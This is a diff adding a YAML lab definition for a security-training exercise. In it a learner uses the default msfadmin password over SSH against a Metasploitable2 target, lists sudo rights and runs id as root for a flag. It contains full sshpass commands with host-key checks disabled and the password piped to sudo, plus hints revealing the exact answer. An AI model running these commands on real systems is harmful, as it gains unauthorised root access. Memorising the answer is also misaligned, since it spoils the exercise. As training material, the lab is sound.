@@ -1,0 +1,98 @@
+id: ssh-09-sudo-privilege-escalation
+name: SSH 09 · Sudo Privilege Escalation
+version: 1.0.0
+category: network-security
+difficulty: advanced
+estimated_minutes: 40
+description: Inspect the sudo rights of the msfadmin account and use them to obtain root proof over SSH.
+environment:
+  provider: libvirt
+  target_image: redrabbit-metasploitable2
+learning_goals:
+- Enumerate sudo permissions after gaining SSH access.
+- Use sudo non-interactively over SSH.
+- Submit proof of root execution.
+suggested_commands:
+- label: List sudo rights (terminal via SSH)
+  command: sshpass -p msfadmin ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o StrictHostKeyChecking=no
+    -o UserKnownHostsFile=/dev/null -p {port_22} msfadmin@{host} "echo msfadmin | sudo -S -l"
+  description: Read the sudo rules for the msfadmin account.
+- label: Run id as root over SSH
+  command: sshpass -p msfadmin ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o StrictHostKeyChecking=no
+    -o UserKnownHostsFile=/dev/null -p {port_22} msfadmin@{host} "echo msfadmin | sudo -S id"
+  description: Use sudo to run id as root and capture the proof line.
+objectives:
+- id: identify-ssh
+  internal: true
+  title: Confirm the SSH service
+  description: Verify that the SSH port is reachable on the target.
+  xp: 10
+  validation:
+    type: service_check
+    port: 22
+- id: submit-escalation
+  title: Submit root execution proof
+  description: Use the sudo rights of msfadmin over SSH to run id as root and submit the uid=0(root) gid=0(root) proof.
+  xp: 60
+  validation:
+    type: flag_check
+    flag_sha256: 557ec02925b1c363772853c8c0679ab5c89ef1ad2b86ebe60c8bbe35a55c8b46
+hints:
+- level: 1
+  objective_id: null
+  text: Run the sudo id command over the authenticated SSH session.
+- level: 2
+  objective_id: null
+  text: The output shows uid=0(root) gid=0(root) followed by groups=0(root). Submit the uid and gid part.
+- level: 3
+  objective_id: null
+  text: 'Submit exactly: uid=0(root) gid=0(root)'
+lessons:
+- id: sudo-rights
+  title: 01 · Check sudo permissions
+  summary: See what the authenticated account is allowed to run with sudo.
+  blocks:
+  - type: text
+    content: Sudo rules determine which commands an authenticated user may run as another user, often root. After logging
+      in as msfadmin, inspect the sudo configuration with sudo -l. The command pipes the account password to sudo -S so it
+      can run non-interactively over SSH.
+  - type: command
+    label: List msfadmin sudo rights
+    command: sshpass -p msfadmin ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o StrictHostKeyChecking=no
+      -o UserKnownHostsFile=/dev/null -p {port_22} msfadmin@{host} "echo msfadmin | sudo -S -l"
+    description: Read the sudo policy for msfadmin over SSH.
+    expected_output: "[sudo] password for msfadmin:\nUser msfadmin may run the following commands on this host:\n    (ALL)\
+      \ ALL"
+    note: The password prompt is printed to stderr and can appear in the terminal output.
+  - type: table
+    title: Sudo finding
+    headers:
+    - Account
+    - Rule
+    rows:
+    - - msfadmin
+      - (ALL) ALL — full sudo access
+  - type: callout
+    tone: danger
+    title: Isolated lab only
+    content: Privilege escalation steps are authorized only against this isolated training target.
+- id: root-proof
+  title: 02 · Prove root execution
+  summary: Use sudo to run id as root and submit the proof.
+  blocks:
+  - type: text
+    content: Because msfadmin may run all commands as root, sudo id returns the root identity. This is the final proof for
+      the SSH progression.
+  - type: command
+    label: Run id as root over SSH
+    command: sshpass -p msfadmin ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o StrictHostKeyChecking=no
+      -o UserKnownHostsFile=/dev/null -p {port_22} msfadmin@{host} "echo msfadmin | sudo -S id"
+    description: Execute id as root through sudo and capture the output.
+    expected_output: '[sudo] password for msfadmin:
+
+      uid=0(root) gid=0(root) groups=0(root)'
+    note: Submit only the uid and gid portion shown above.
+  - type: callout
+    tone: info
+    title: Submit your answer
+    content: Submit the uid and gid proof exactly as uid=0(root) gid=0(root).
